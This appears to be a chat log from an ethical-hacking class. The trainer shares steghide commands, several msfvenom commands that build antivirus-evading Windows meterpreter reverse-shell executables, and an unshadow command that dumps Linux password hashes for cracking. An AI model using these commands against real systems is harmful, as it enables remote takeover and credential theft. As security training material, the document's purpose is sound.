@@ -1,0 +1,27 @@
+00:09:11	HS Trainer:	sudo apt install steghide
+00:18:17	Prateeksha Hugar:	its only file name i guess sir?
+00:22:47	Javed P:	working
+00:22:49	Javed P:	try
+00:22:51	Javed P:	┌──(root㉿kali)-[/home/kali/Downloads]└─# steghide embed -cf pika.jpeg -ef secret.txtEnter passphrase:Re-Enter passphrase:embedding "secret.txt" in "pika.jpeg"... done┌──(root㉿kali)-[/home/kali/Downloads]└─#
+00:25:13	HS Trainer:	steghide embed -cf /home/kali/Desktop/kitty.jpg -ef /home/kali/Desktop/topsecret.txt
+00:35:13	HS Trainer:	steghide extract -sf /home/kali/Desktop/kitty.jpg
+00:38:51	HS Trainer:	Replying to "┌──(root㉿kali)-[/hom..."
+
+Thanks for sharing . Suddenly after 1 month afterwards I was doing this task once again. suddenly it went out of mind. but caught it by checking options.
+00:49:18	HS Trainer:	antiscan.me
+00:52:56	HS Trainer:	sudo msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=192.168.0.174 LPORT=2222 -f exe --platform windows -a x64 -e x86/shikata_ga_nai -i 10 -o /home/kali/Desktop/testsetup.exe
+00:54:24	HS Trainer:	virustotal.com
+01:03:51	HS Trainer:	sudo msfvenom -p windows/meterpreter/reverse_tcp LHOST=192.168.0.174 LPORT=1212 -f exe -e cmd/powershell_base64 -i 15 -o /home/kali/Desktop/toyota.exe
+01:13:42	HS Trainer:	sudo msfvenom -p windows/meterpreter/reverse_tcp LHOST=192.168.0.174 LPORT=1212 --platform windows -e x86/shikata_ga_nai -i 20 -f raw | sudo msfvenom -e cmd/powershell_base64 --platform windows -a x86 -i 15 -f raw | sudo msfvenom -e cmd/base64 --platform windows -a x86 -i 12 -f exe -o /home/kali/Desktop/duplar.exe
+01:36:39	Sravan Kumar Gavara:	yeS
+01:43:29	HS Trainer:	sudo unshadow /etc/passwd /etc/shadow > linuxpasswords.txt
+01:51:40	HS Trainer:	d6a6bc0db10694a2d90e3a69648f3a03
+01:54:44	HS Trainer:	hash-identifier
+01:57:56	sai karthik sastry guggilla:	decode
+02:00:40	HS Trainer:	https://gchq.github.io/CyberChef/
+02:04:04	HS Trainer:	Tango Hotel Echo Foxtrot Lima Alfa Golf Yankee Oscar Uniform Alfa Romeo Echo Lima Oscar Oscar Kilo India November Golf Foxtrot Oscar Romeo India Sierra Papa Oscar Oscar Charlie Hotel India Echo
+02:51:57	subhani shaik:	yes
+03:02:55	subhani shaik:	Okay
+03:05:20	HS Trainer:	inquiry@hackerschool.in
+03:05:36	subhani shaik:	For Pentesting whom need to contact
+03:08:10	Javed P:	Thank you Sir,
